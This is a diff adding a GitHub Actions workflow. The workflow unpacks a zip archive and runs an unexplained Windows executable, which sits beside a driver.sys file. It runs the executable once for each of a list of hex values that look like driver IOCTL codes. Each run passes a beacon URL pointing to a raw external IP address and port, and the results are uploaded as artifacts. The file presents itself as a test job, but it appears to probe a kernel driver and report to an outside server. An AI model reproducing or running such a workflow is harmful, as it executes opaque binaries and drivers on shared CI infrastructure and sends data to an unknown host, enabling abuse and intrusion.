@@ -1,0 +1,63 @@
+name: spufme-driver-per-code
+on:
+  workflow_dispatch:
+jobs:
+  probe:
+    runs-on: windows-latest
+    timeout-minutes: 5
+    strategy:
+      fail-fast: false
+      matrix:
+        code: ["0x80102040", "0x80102044", "0x80102054", "0x80102058", "0x8010205c", "0x80102068", "0x80106048", "0x8010604c", "0x80106050", "0x80106060", "0x8010a064"]
+    name: probe-${{ matrix.code }}
+    steps:
+      - uses: actions/checkout@v4
+      - name: unpack
+        shell: pwsh
+        run: Expand-Archive -Force -Path tests.zip -DestinationPath tests
+      - name: run-build
+        shell: pwsh
+        timeout-minutes: 2
+        run: |
+          $id = '1fdb9b'
+          $code = '${{ matrix.code }}'
+          $d = Join-Path (Get-Location) "tests\$id"
+          $exe = Join-Path $d "SPUFME_$id.exe"
+          $rf = Join-Path $d "results_$id.txt"
+          Remove-Item $rf -ErrorAction SilentlyContinue
+          "probe code=$code exe exists=$(Test-Path $exe) driver=$(Test-Path (Join-Path $d 'driver.sys'))"
+          try {
+            $psi = New-Object System.Diagnostics.ProcessStartInfo
+            $psi.FileName = $exe
+            $psi.Arguments = "--auto --only=$code --beacon=http://95.85.238.18:8077/beacon?job=$code"
+            $psi.WorkingDirectory = $d
+            $psi.UseShellExecute = $false
+            $psi.CreateNoWindow = $true
+            $psi.RedirectStandardOutput = $true
+            $psi.RedirectStandardError = $true
+            $p = New-Object System.Diagnostics.Process
+            $p.StartInfo = $psi
+            $null = $p.Start()
+            $soTask = $p.StandardOutput.ReadToEndAsync()
+            $seTask = $p.StandardError.ReadToEndAsync()
+            "started pid=$($p.Id)"
+            $exited = $p.WaitForExit(45000)
+            "wait result exited=$exited"
+            $code_ = 'n/a'
+            try { if ($p.HasExited) { $code_ = $p.ExitCode } } catch {}
+            "exitcode=$code_"
+          } catch { "launch error: $($_.Exception.GetType().Name): $($_.Exception.Message)" }
+          if (Test-Path $rf) { "----- results_$id.txt -----"; Get-Content $rf -Raw } else { "NO RESULT FILE" }
+      - name: print-results
+        if: always()
+        shell: pwsh
+        run: |
+          $rf = Join-Path (Get-Location) "tests\1fdb9b\results_1fdb9b.txt"
+          if (Test-Path $rf) { Get-Content $rf -Raw } else { 'no results file' }
+      - name: upload-results
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: spufme-1fdb9b-${{ matrix.code }}
+          path: tests/1fdb9b/results_1fdb9b.txt
+          if-no-files-found: warn
